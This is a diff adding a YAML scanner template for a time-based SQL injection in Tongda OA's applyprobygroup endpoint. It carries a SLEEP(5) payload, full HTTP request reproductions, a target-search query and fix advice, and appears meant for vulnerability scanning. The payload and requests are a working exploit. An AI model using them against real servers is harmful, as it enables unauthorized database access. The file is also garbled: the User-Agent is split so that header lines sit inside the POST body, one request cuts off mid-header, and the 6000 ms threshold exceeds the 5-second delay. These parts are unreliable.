@@ -1,0 +1,108 @@
+Id:
+VulnIde: 'vuln-Tss-0383-2'
+Name: '通达OA pro_id存在前台SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/general/appbuilder/web/officeproduct/productapply/applyprobygroup'
+    Headers: |-
+      UserAgent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_11_2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.103 Safar
+    PostData: |-
+      i/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Accept-Language: en,zh-CN;q=0.9,zh;q=0.8
+      Connection: close
+      arr[5][pro_id]=151' AND (SELECT 8770 FROM (SELECT(1))STfQ) AND 'nbmT'='nbmT
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/general/appbuilder/web/officeproduct/productapply/applyprobygroup'
+    Headers: |-
+      UserAgent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_11_2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.103 Safar
+    PostData: |-
+      i/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Accept-Language: en,zh-CN;q=0.9,zh;q=0.8
+      Connection: close
+      arr[5][pro_id]=151' AND (SELECT 8770 FROM (SELECT(SLEEP(5)))STfQ) AND 'nbmT'='nbmT
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  通达OA（Office Anywhere网络智能办公系统）是由北京通达信科科技有限公司自主研发的协同办公自动化软件，是与中国企业管理实践相结合形成的综合管理办公平台。通达OA为各行业不同规模的众多用户提供信息化管理能力，包括流程审批、行政办公、日常事务、数据统计分析、即时通讯、移动办公等，帮助广大用户降低沟通和管理成本，提升生产和决策效率。通达OA pro_id存在前台SQL注入漏洞,攻击者通过漏洞可以获取数据库信息。
+
+  二、影响版本
+
+  通达OA V11.2-V11.6
+
+  三、资产测绘
+
+  hunter
+
+  app.name="通达 OA"
+
+  特征
+
+
+
+
+
+  四、漏洞复现
+
+
+  POST /general/appbuilder/web/officeproduct/productapply/applyprobygroup HTTP/1.1
+  Host: {hostname}
+  Content-Length: 39
+  X-Requested-With: XMLHttpRequest
+  UserAgent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_11_2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.103 Safar
+  i/537.36
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  Accept-Language: en,zh-CN;q=0.9,zh;q=0.8
+  Connection: close
+
+  arr[5][pro_id]=151' AND (SELECT 8770 FROM (SELECT(SLEEP(5)))STfQ) AND 'nbmT'='nbmT
+
+
+
+
+
+  sqlmap
+
+
+  POST /general/appbuilder/web/officeproduct/productapply/applyprobygroup HTTP/1.1
+  Host: {hostname}
+  Content-Length: 39
+  X-Requested-With: XMLHttpRequest
+  UserAgent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_11_2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.103 Safar
+  i/537.36
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  Accept-Language: en,zh-CN;q=0.9,zh;q=0.8
+  Conn
+  【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-5359）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
